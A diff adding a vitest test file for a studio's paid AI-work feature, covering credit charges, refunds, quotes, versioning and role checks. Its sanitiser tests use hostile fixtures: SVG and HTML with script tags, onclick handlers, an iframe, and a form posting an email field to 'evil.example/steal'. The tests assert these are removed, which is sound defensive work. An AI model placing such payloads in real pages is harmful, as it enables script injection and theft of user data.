@@ -1,0 +1,306 @@
+// studio.runAiWork (client call 2026-11-07, P12): a row set to Pantara AI is made by the engine for credits, once, and refunded when it fails.
+import { describe, it, expect, afterEach } from "vitest";
+import { db } from "@/core/db/client";
+import { uuidv7 } from "@/core/ids";
+import { setEngineForTests, type DecisionEngine, type WorkRequest, type WorkResult } from "@/core/ports/engine";
+import { quoteAiWork, runAiWork, editAiWork, sizeAiChange, changeAiWork } from "../acts/ai-work";
+import { doAiWork } from "../jobs";
+import { aiWorkById, threadOfPlan, aiWorksOf } from "../ai-queries";
+import { actorFor, makeCompany, makePerson } from "../../../../tests/setup/helpers";
+
+const LOGO = `<svg viewBox="0 0 10 10"><circle cx="5" cy="5" r="4" fill="#f60" onclick="alert(1)"/><script>alert(2)</script></svg>`;
+const fake = (work: (r: WorkRequest) => Promise<WorkResult>): DecisionEngine => ({ name: "jev", async decompose() { return { outcome: "error" }; }, async answer() { return { outcome: "refused", reason: "no" }; }, work });
+const seen: WorkRequest[] = [];
+const ok = fake(async (r) => { seen.push(r); return { outcome: "answered", title: "Bean & Co mark", body: "A warm round mark.", svg: r.visual ? LOGO : null, sources: [], usage: { inputTokens: 10, outputTokens: 20, model: "jev-0.1" } }; });
+
+afterEach(() => { setEngineForTests(null); seen.length = 0; });
+
+const row = (seq: number, o: Record<string, unknown> = {}) => ({ seq, title: `Job ${seq}`, fieldId: "DS", typeCode: null, price: null, currency: "GBP", criteria: [`Check ${seq}`], scope: null, phase: "build", dependsOn: [], postedJobId: null, ...o });
+
+async function setUp(rows: Record<string, unknown>[] = [row(1, { title: "Logo for the cafe", by: "ai", ai: { can: true, kind: "brand", what: "A logo concept" } }), row(2, { ai: { can: true, kind: "research", what: "A report" } }), row(3)]) {
+  const p = await makePerson(); const co = await makeCompany(p.id);
+  await db().insertInto("identity_checks").values({ id: crypto.randomUUID(), person_id: p.id, kind: "person", provider: "manual", state: "passed", checked_by: "test", checked_at: new Date() }).execute();
+  const actor = await actorFor(p.id, co.id, "owner");
+  const id = uuidv7();
+  await db().insertInto("studio_plans").values({ id, company_id: co.id, person_id: p.id, objective: "Open a cafe in Central London", state: "draft", rows: JSON.stringify(rows) }).execute();
+  const ledger = () => db().selectFrom("credit_ledger").select(["delta", "reason"]).where("company_id", "=", co.id).where("reason", "~", "^(spend|refund):ai_").orderBy("at").execute();
+  return { actor, id, co, ledger };
+}
+
+/** The run started after commit and the test's own call race for the claim; whichever wins, wait until the row has landed. */
+async function settled(workId: string) {
+  await doAiWork(workId);
+  for (let i = 0; i < 100; i++) {
+    const w = await db().selectFrom("studio_ai_works").selectAll().where("id", "=", workId).executeTakeFirstOrThrow();
+    if (w.state !== "running") return w;
+    await new Promise((r) => setTimeout(r, 50));
+  }
+  throw new Error("still running");
+}
+/** The member's two presses: the free check, then Confirm on its price. A check that says no, or opens work already there, is the answer. */
+async function ask(input: { planId: string; seq: number; redo?: boolean }, opts: Parameters<typeof quoteAiWork>[1]) {
+  const q = await quoteAiWork(input, opts);
+  if (!q.ok || (q.shows as { state?: string }).state !== "quoted") return q;
+  return runAiWork({ quoteId: (q as { shows: { quoteId: string } }).shows.quoteId }, opts);
+}
+const workIdOf = (out: unknown) => (out as { shows: { workId: string } }).shows.workId;
+
+describe("studio.runAiWork", () => {
+  it("spends 25 credits in the same write as the work, makes it, and keeps only the safe drawing", async () => {
+    setEngineForTests(ok);
+    const s = await setUp();
+    const out = await ask({ planId: s.id, seq: 1 }, { actor: s.actor });
+    expect(out).toMatchObject({ ok: true, says: expect.stringMatching(/25 credits used; 335 left/), href: expect.stringMatching(new RegExp(`^/studio/${s.id}/ai/`)) });
+    const w = await settled(workIdOf(out));
+    expect(w).toMatchObject({ state: "done", kind: "visual", title: "Bean & Co mark", body: "A warm round mark.", credits: 25 });
+    expect(w.svg).toContain("<circle");
+    expect(w.svg).not.toMatch(/onclick|script/);
+    expect(w.engine_call_id).not.toBeNull();
+    expect(await s.ledger()).toEqual([{ delta: -25, reason: "spend:ai_work" }]);
+    expect(seen[0]).toMatchObject({ objective: "Open a cafe in Central London", title: "Logo for the cafe", what: "A logo concept", visual: true });
+    expect((await aiWorkById(w.id, s.co.id))?.objective).toBe("Open a cafe in Central London");
+  });
+
+  it("a second press while it runs, or after it is made, charges nothing and opens the same work; redo makes it again", async () => {
+    let release!: () => void;
+    const gate = new Promise<void>((r) => { release = r; });
+    setEngineForTests(fake(async () => { await gate; return { outcome: "answered", title: "Report", body: "Body", svg: LOGO, sources: [] }; }));
+    const s = await setUp();
+    const first = await ask({ planId: s.id, seq: 1 }, { actor: s.actor });
+    const again = await ask({ planId: s.id, seq: 1 }, { actor: s.actor });
+    expect(again).toMatchObject({ ok: true, shows: { workId: workIdOf(first), state: "running", credits: 0 } });
+    release();
+    await settled(workIdOf(first));
+    expect(await ask({ planId: s.id, seq: 1 }, { actor: s.actor })).toMatchObject({ ok: true, shows: { workId: workIdOf(first), state: "done", credits: 0 } });
+    const redo = await ask({ planId: s.id, seq: 1, redo: true }, { actor: s.actor });
+    expect(workIdOf(redo)).not.toBe(workIdOf(first));
+    await settled(workIdOf(redo));
+    expect((await s.ledger()).map((l) => l.delta)).toEqual([-25, -25]);
+  });
+
+  it("a quote given before the row was made cannot be confirmed afterwards to charge for it again (PR 28 review)", async () => {
+    setEngineForTests(ok);
+    const s = await setUp();
+    const q1 = await quoteAiWork({ planId: s.id, seq: 1 }, { actor: s.actor });
+    const q2 = await quoteAiWork({ planId: s.id, seq: 1 }, { actor: s.actor }); // a second tab, or a double press on the free check
+    const first = await runAiWork({ quoteId: (q1 as { shows: { quoteId: string } }).shows.quoteId }, { actor: s.actor });
+    await settled(workIdOf(first));
+    expect(await runAiWork({ quoteId: (q2 as { shows: { quoteId: string } }).shows.quoteId }, { actor: s.actor })).toMatchObject({ ok: true, shows: { workId: workIdOf(first), state: "done", credits: 0 } });
+    expect((await s.ledger()).map((l) => l.delta)).toEqual([-25]);
+  });
+
+  it("gives the credits back once when the engine fails, and says so in words", async () => {
+    setEngineForTests(fake(async () => { throw new Error("boom"); }));
+    const s = await setUp();
+    const out = await ask({ planId: s.id, seq: 1 }, { actor: s.actor });
+    const w = await settled(workIdOf(out));
+    expect(w).toMatchObject({ state: "failed", error: expect.stringMatching(/credits are back/) });
+    await doAiWork(w.id); // the queue's copy finds it failed already
+    expect((await s.ledger()).map((l) => [l.delta, l.reason])).toEqual([[-25, "spend:ai_work"], [25, "refund:ai_work"]]);
+  });
+
+  it("refunds a refusal too", async () => {
+    setEngineForTests(fake(async () => ({ outcome: "refused", reason: "Pantara AI cannot make this piece; post it to the market instead." })));
+    const s = await setUp();
+    const w = await settled(workIdOf(await ask({ planId: s.id, seq: 1 }, { actor: s.actor })));
+    expect(w.error).toMatch(/^Pantara AI cannot make this piece/);
+    expect((await s.ledger()).map((l) => l.delta)).toEqual([-25, 25]);
+  });
+
+  it("refuses a row set to the market, one Pantara AI cannot make, a posted row, a missing row, another company's plan, and too few credits", async () => {
+    setEngineForTests(ok);
+    const s = await setUp([row(1, { by: "ai", ai: { can: true, kind: "brand", what: "A logo" } }), row(2, { ai: { can: true, kind: "research", what: "A report" } }), row(3, { by: "ai" }), row(4, { by: "ai", ai: { can: false } }), row(5, { by: "ai", ai: { can: true }, postedJobId: "00000000-0000-4000-8000-0000000000aa" })]);
+    expect(await ask({ planId: s.id, seq: 2 }, { actor: s.actor })).toMatchObject({ ok: false, code: "by-market" });
+    expect(await ask({ planId: s.id, seq: 3 }, { actor: s.actor })).toMatchObject({ ok: false, code: "not-ai" });
+    expect(await ask({ planId: s.id, seq: 4 }, { actor: s.actor })).toMatchObject({ ok: false, code: "not-ai" });
+    expect(await ask({ planId: s.id, seq: 5 }, { actor: s.actor })).toMatchObject({ ok: false, code: "posted-row" });
+    expect(await ask({ planId: s.id, seq: 9 }, { actor: s.actor })).toMatchObject({ ok: false, code: "not-found" });
+    const other = await setUp();
+    expect(await ask({ planId: s.id, seq: 1 }, { actor: other.actor })).toMatchObject({ ok: false, code: "not-found" });
+    await db().insertInto("credit_ledger").values({ id: uuidv7(), company_id: s.co.id, delta: -350, balance_after: 0, reason: "spend:test" }).execute();
+    expect(await ask({ planId: s.id, seq: 1 }, { actor: s.actor })).toMatchObject({ ok: false, code: "no-credits", says: expect.stringMatching(/costs 25/) });
+    expect(await db().selectFrom("studio_ai_works").select("id").where("plan_id", "=", s.id).where("state", "<>", "quoted").execute()).toHaveLength(0);
+    expect(await s.ledger()).toEqual([]);
+  });
+
+  it("refuses a viewer in Pantara AI work's own words, before charging", async () => {
+    setEngineForTests(ok);
+    const s = await setUp();
+    const viewer = await makePerson();
+    await db().insertInto("memberships").values({ id: uuidv7(), person_id: viewer.id, company_id: s.co.id, role: "viewer" }).execute();
+    expect(await ask({ planId: s.id, seq: 1 }, { actor: await actorFor(viewer.id, s.co.id, "viewer") })).toMatchObject({ ok: false, code: "not-allowed", says: "Only an owner or a manager can spend credits on Pantara AI work." });
+    expect(await s.ledger()).toEqual([]);
+  });
+
+  it("refuses before charging when no adapter can do the work", async () => {
+    setEngineForTests({ name: "rules", async decompose() { return { outcome: "error" }; }, async answer() { return { outcome: "refused", reason: "no" }; } });
+    const s = await setUp();
+    expect(await ask({ planId: s.id, seq: 1 }, { actor: s.actor })).toMatchObject({ ok: false, code: "no-model" });
+    expect(await s.ledger()).toEqual([]);
+  });
+});
+
+const BRAND = `<svg viewBox="0 0 100 60"><circle cx="20" cy="30" r="12" fill="#c2410c"/><text id="name" x="40" y="34" fill="#1f2937">Bean</text></svg>`;
+const META = { name: "Bean", working: true, tagline: null, palette: [{ name: "Ember", hex: "#c2410c" }, { name: "Ink", hex: "#1f2937" }], type: { heading: "Fraunces", body: "Inter" } };
+const branded = (calls: WorkRequest[] = []) => fake(async (r) => { calls.push(r); return { outcome: "answered", title: "Bean mark", body: "## The idea\nBean, warm. Ember is #c2410c.", svg: BRAND, meta: META, sources: [] }; });
+
+describe("versions, free edits and priced changes (client feedback 2026-11-08)", () => {
+  it("brands with the company's own name, and an edit is a free new version redrawn on the server", async () => {
+    const calls: WorkRequest[] = []; setEngineForTests(branded(calls));
+    const s = await setUp();
+    const first = await settled(workIdOf(await ask({ planId: s.id, seq: 1 }, { actor: s.actor })));
+    expect(calls[0]).toMatchObject({ company: expect.stringMatching(/^Company /) });
+    expect(first.meta).toMatchObject({ name: "Bean", working: true });
+    const out = await editAiWork({ workId: first.id, name: "Kiln", recolour: [{ from: "#c2410c", to: "#0b3d91" }] }, { actor: s.actor });
+    expect(out).toMatchObject({ ok: true, says: expect.stringMatching(/^Saved as version 2, free/) });
+    const v2 = await db().selectFrom("studio_ai_works").selectAll().where("id", "=", workIdOf(out)).executeTakeFirstOrThrow();
+    expect(v2).toMatchObject({ version: 2, root_id: first.id, from_id: first.id, credits: 0, state: "done", body: "## The idea\nKiln, warm. Ember is #0b3d91." });
+    expect(v2.svg).toContain(">Kiln</text>"); expect(v2.svg).toContain('fill="#0b3d91"');
+    expect(v2.meta).toMatchObject({ name: "Kiln", working: false, palette: [{ name: "Ember", hex: "#0b3d91" }, { name: "Ink", hex: "#1f2937" }] });
+    expect(await editAiWork({ workId: v2.id, name: "Kiln" }, { actor: s.actor })).toMatchObject({ ok: false, code: "empty" });
+    // the old name is replaced as a whole word only (PR 28 review)
+    await db().updateTable("studio_ai_works").set({ body: "Kiln, from the Kilnworks: kilns and Kiln." }).where("id", "=", v2.id).execute();
+    const v3 = await db().selectFrom("studio_ai_works").selectAll().where("id", "=", workIdOf(await editAiWork({ workId: v2.id, name: "Ash" }, { actor: s.actor }))).executeTakeFirstOrThrow();
+    expect(v3.body).toBe("Ash, from the Kilnworks: kilns and Ash.");
+    expect((await s.ledger()).map((l) => l.delta)).toEqual([-25]);
+  });
+
+  it("sizes a change and shows its price before anything is spent; the confirmed change is the next version, from the one it changes", async () => {
+    const calls: WorkRequest[] = []; setEngineForTests(branded(calls));
+    const s = await setUp();
+    const first = await settled(workIdOf(await ask({ planId: s.id, seq: 1 }, { actor: s.actor })));
+    const q = await sizeAiChange({ workId: first.id, ask: "Make the orange a bit warmer" }, { actor: s.actor });
+    expect(q).toMatchObject({ ok: true, says: expect.stringMatching(/^A small tweak · 2 credits/), shows: { size: "small", credits: 2 } });
+    expect((await s.ledger()).map((l) => l.delta)).toEqual([-25]);
+    const quoteId = (q as { shows: { quoteId: string } }).shows.quoteId;
+    const ran = await changeAiWork({ quoteId }, { actor: s.actor });
+    expect(ran).toMatchObject({ ok: true, shows: { workId: quoteId, state: "running", credits: 2 } });
+    expect(await changeAiWork({ quoteId }, { actor: s.actor })).toMatchObject({ ok: true, shows: { credits: 0 } }); // a second confirm spends nothing
+    const v2 = await settled(quoteId);
+    expect(v2).toMatchObject({ state: "done", version: 2, root_id: first.id, size: "small" });
+    expect(calls[1]!.change).toMatchObject({ ask: "Make the orange a bit warmer", size: "small", svg: first.svg });
+    expect((await s.ledger()).map((l) => [l.delta, l.reason])).toEqual([[-25, "spend:ai_work"], [-2, "spend:ai_change_small"]]);
+  });
+
+  it("refunds a change that fails at its own kind, and refuses a viewer, a quote of another company's and a piece still running", async () => {
+    setEngineForTests(branded());
+    const s = await setUp();
+    const first = await settled(workIdOf(await ask({ planId: s.id, seq: 1 }, { actor: s.actor })));
+    const q = await sizeAiChange({ workId: first.id, ask: "Change the shape of the mark to a square" }, { actor: s.actor });
+    expect(q).toMatchObject({ ok: true, shows: { size: "big", credits: 10 } });
+    const quoteId = (q as { shows: { quoteId: string } }).shows.quoteId;
+    const other = await setUp();
+    expect(await changeAiWork({ quoteId }, { actor: other.actor })).toMatchObject({ ok: false, code: "not-found" });
+    const viewer = await makePerson();
+    await db().insertInto("memberships").values({ id: uuidv7(), person_id: viewer.id, company_id: s.co.id, role: "viewer" }).execute();
+    expect(await editAiWork({ workId: first.id, name: "Kiln" }, { actor: await actorFor(viewer.id, s.co.id, "viewer") })).toMatchObject({ ok: false, code: "not-allowed" });
+    setEngineForTests(fake(async () => { throw new Error("boom"); }));
+    await settled(workIdOf(await changeAiWork({ quoteId }, { actor: s.actor })));
+    expect((await s.ledger()).map((l) => [l.delta, l.reason])).toEqual([[-25, "spend:ai_work"], [-10, "spend:ai_change_big"], [10, "refund:ai_change_big"]]);
+    // a piece with no made version yet has nothing to change
+    const running = uuidv7();
+    await db().insertInto("studio_ai_works").values({ id: running, company_id: s.co.id, person_id: s.actor.personId, plan_id: s.id, seq: 2, kind: "text", title: "Report", state: "running" }).execute();
+    expect(await sizeAiChange({ workId: running, ask: "Shorter please" }, { actor: s.actor })).toMatchObject({ ok: false, code: "not-done" });
+  });
+
+  it("a change asked from an older version builds on the newest, and keeps its free rename (QA 2026-11-08)", async () => {
+    const calls: WorkRequest[] = []; setEngineForTests(branded(calls));
+    const s = await setUp();
+    const v1 = await settled(workIdOf(await ask({ planId: s.id, seq: 1 }, { actor: s.actor })));
+    const v2 = workIdOf(await editAiWork({ workId: v1.id, name: "Kestrel Roasters", tagline: "Roasted on Old Street" }, { actor: s.actor }));
+    const q = await sizeAiChange({ workId: v1.id, ask: "Make the orange a bit warmer" }, { actor: s.actor }); // asked from version 1's page
+    const v3 = await settled(workIdOf(await changeAiWork({ quoteId: (q as { shows: { quoteId: string } }).shows.quoteId }, { actor: s.actor })));
+    expect(v3).toMatchObject({ version: 3, from_id: v2, state: "done" });
+    expect(calls[1]!.change).toMatchObject({ meta: expect.objectContaining({ name: "Kestrel Roasters" }) });
+    // the fake answers with the first version's name, as the model did: the rename stands
+    expect(v3.meta).toMatchObject({ name: "Kestrel Roasters", working: false, tagline: "Roasted on Old Street" });
+    expect(v3.svg).toContain(">Kestrel Roasters</text>");
+    expect(v3.svg).toContain('id="tagline"');
+  });
+
+  it("a visual piece is not done without its drawing: the drawing is asked for once more, and with none it fails and the credits come back (user report 2026-11-08)", async () => {
+    const calls: WorkRequest[] = [];
+    const guideOnly = (svgOnRedraw: string | null) => fake(async (r) => { calls.push(r); return r.redraw ? { outcome: "answered", title: r.title, body: "", svg: svgOnRedraw, sources: [] } : { outcome: "answered", title: "Nemo Shoes Brand Guide", body: "## The idea\nShoes.", svg: null, meta: META, sources: [] }; });
+    setEngineForTests(guideOnly(null));
+    const s = await setUp();
+    const w = await settled(workIdOf(await ask({ planId: s.id, seq: 1 }, { actor: s.actor })));
+    expect(calls.map((c) => !!c.redraw)).toEqual([false, true]);
+    expect(calls[1]!.redraw).toMatchObject({ meta: expect.objectContaining({ name: "Bean" }), body: "## The idea\nShoes." });
+    expect(w).toMatchObject({ state: "failed", error: expect.stringMatching(/^The drawing didn't come out; your credits are back/), svg: null });
+    expect((await s.ledger()).map((l) => [l.delta, l.reason])).toEqual([[-25, "spend:ai_work"], [25, "refund:ai_work"]]);
+    // a drawing the sanitiser throws away counts as none
+    calls.length = 0; setEngineForTests(guideOnly("<div>not a drawing</div>"));
+    const t = await setUp();
+    expect(await settled(workIdOf(await ask({ planId: t.id, seq: 1 }, { actor: t.actor })))).toMatchObject({ state: "failed" });
+    // and a drawing that comes on the second ask makes it done
+    calls.length = 0; setEngineForTests(guideOnly(BRAND));
+    const u = await setUp();
+    const ok2 = await settled(workIdOf(await ask({ planId: u.id, seq: 1 }, { actor: u.actor })));
+    expect(ok2).toMatchObject({ state: "done", body: "## The idea\nShoes." });
+    expect(ok2.svg).toContain('id="name"');
+    expect((await u.ledger()).map((l) => l.delta)).toEqual([-25]);
+  });
+
+  it("checks for free and names the price before anything is spent; Confirm spends it once; a no is said and costs nothing (user decision 2026-11-08)", async () => {
+    setEngineForTests(ok);
+    const s = await setUp([row(1, { title: "Logo for the cafe", by: "ai", ai: { can: true, kind: "logo concept", what: "A logo concept" } }), row(2, { title: "Short launch note", fieldId: "GR", by: "ai", ai: { can: true, kind: "copy", what: "A launch note" } })]);
+    const q = await quoteAiWork({ planId: s.id, seq: 1 }, { actor: s.actor });
+    expect(q).toMatchObject({ ok: true, says: expect.stringMatching(/^Pantara AI can make: A logo concept: colour and black-and-white SVG.* · 25 credits\.$/), shows: { state: "quoted", size: "large", credits: 25 } });
+    expect(await s.ledger()).toEqual([]);
+    const quoteId = (q as { shows: { quoteId: string } }).shows.quoteId;
+    expect(await runAiWork({ quoteId }, { actor: s.actor })).toMatchObject({ ok: true, shows: { state: "running", credits: 25 } });
+    expect(await runAiWork({ quoteId }, { actor: s.actor })).toMatchObject({ ok: true, shows: { credits: 0 } });
+    await settled(quoteId);
+    const small = await quoteAiWork({ planId: s.id, seq: 2 }, { actor: s.actor });
+    expect(small).toMatchObject({ ok: true, shows: { size: "small", credits: 5 } });
+    // a stale quote is asked again, never charged at its old price
+    const smallId = (small as { shows: { quoteId: string } }).shows.quoteId;
+    await db().updateTable("studio_ai_works").set({ created_at: new Date(Date.now() - 2 * 3600_000) }).where("id", "=", smallId).execute();
+    expect(await runAiWork({ quoteId: smallId }, { actor: s.actor })).toMatchObject({ ok: false, code: "stale" });
+    setEngineForTests({ ...ok, async scopeWork() { return { can: false, delivers: "", size: "small", why: "A real photo shoot needs a photographer." }; } });
+    expect(await quoteAiWork({ planId: s.id, seq: 2 }, { actor: s.actor })).toMatchObject({ ok: false, code: "ai-cannot", says: "A real photo shoot needs a photographer. Nothing was charged." });
+    expect((await s.ledger()).map((l) => [l.delta, l.reason])).toEqual([[-25, "spend:ai_work"]]);
+  });
+
+  it("makes a website preview beside a market row: sanitised, with the brand's logo, and refunds when no page comes out (user decision 2026-11-08)", async () => {
+    const page = `<!doctype html><html><head><style>.page{display:none}.page:target{display:block}body{background:url(https://evil.example/x.png)}</style><script>alert(1)</script></head><body><nav><a href="#home">Home</a><a href="https://evil.example">Out</a></nav><section id="home" class="page" onclick="alert(2)"><img src="{{logo}}" alt="logo"><h1>Nemo Shoes</h1><iframe src="https://evil.example"></iframe><form action="https://evil.example/steal"><input type="text" name="email"><button type="submit">Join</button></form></section></body></html>`;
+    const calls: WorkRequest[] = [];
+    setEngineForTests(fake(async (r) => { calls.push(r); return r.site ? { outcome: "answered", title: "Shop preview", body: "## Pages\nHome.", svg: null, html: page, sources: [] } : { outcome: "answered", title: "Nemo mark", body: "## The idea\nShoes.", svg: BRAND, meta: META, sources: [] }; }));
+    const s = await setUp([row(1, { title: "Logo for Nemo Shoes", by: "ai", ai: { can: true, kind: "logo concept", what: "A logo" } }), row(2, { title: "Online shop website", fieldId: "FE", ai: { can: true, kind: "website preview", what: "A clickable preview" } })]);
+    await settled(workIdOf(await ask({ planId: s.id, seq: 1 }, { actor: s.actor })));
+    const w = await settled(workIdOf(await ask({ planId: s.id, seq: 2 }, { actor: s.actor }))); // set to the market, and still previewed
+    expect(calls.at(-1)).toMatchObject({ site: true, visual: false });
+    expect(w).toMatchObject({ state: "done", kind: "site", svg: null });
+    expect(w.html).toContain("Content-Security-Policy");
+    expect(w.html).toContain('<a href="#home">Home</a>');
+    expect(w.html).toContain('src="data:image/svg+xml;base64,');
+    expect(w.html).not.toMatch(/<script|alert|onclick|<iframe|evil\.example/);
+    expect(w.html).toContain('<form action="#">');
+    setEngineForTests(fake(async (r) => ({ outcome: "answered", title: "Shop preview", body: "## Pages\nHome.", svg: null, html: r.redraw ? "<script>alert(1)</script>" : null, sources: [] })));
+    const f = await settled(workIdOf(await ask({ planId: s.id, seq: 2, redo: true }, { actor: s.actor })));
+    expect(f).toMatchObject({ state: "failed", error: expect.stringMatching(/^The preview didn't come out; your credits are back/) });
+    const ledger = (await s.ledger()).map((l) => l.delta);
+    expect(ledger.reduce((a, b) => a + b, 0)).toBe(-50); // the logo and the first preview; the failed one came back
+  });
+
+  it("finds the way back to the person's own conversation that holds the plan, and nobody else's", async () => {
+    const s = await setUp();
+    expect(await threadOfPlan(s.id, s.co.id, s.actor.personId)).toBeNull();
+    const other = await makePerson();
+    await db().insertInto("assistant_threads").values({ id: uuidv7(), company_id: s.co.id, person_id: other.id, title: "Theirs", plan_ids: [s.id] }).execute();
+    expect(await threadOfPlan(s.id, s.co.id, s.actor.personId)).toBeNull();
+    const mine = uuidv7();
+    await db().insertInto("assistant_threads").values({ id: mine, company_id: s.co.id, person_id: s.actor.personId, title: "Cafe launch", plan_ids: [s.id] }).execute();
+    expect(await threadOfPlan(s.id, s.co.id, s.actor.personId)).toEqual({ id: mine, title: "Cafe launch" });
+  });
+
+  it("a row now previewed counts only its preview as its work; an older piece of another kind is left at its own address (QA 2026-11-08)", async () => {
+    setEngineForTests(ok);
+    const s = await setUp([row(1, { title: "Online shop website", fieldId: "FE", ai: { can: true, kind: "website preview", what: "A clickable preview" } })]);
+    const old = uuidv7();
+    await db().insertInto("studio_ai_works").values({ id: old, company_id: s.co.id, person_id: s.actor.personId, plan_id: s.id, seq: 1, kind: "text", title: "Nemo Shoes Brand Guide", state: "done", body: "Guide" }).execute();
+    expect((await aiWorksOf(s.id, s.co.id)).has(1)).toBe(false);
+    expect(await quoteAiWork({ planId: s.id, seq: 1 }, { actor: s.actor })).toMatchObject({ ok: true, shows: { state: "quoted" } });
+    expect(await aiWorkById(old, s.co.id)).toMatchObject({ title: "Nemo Shoes Brand Guide" });
+  });
+});
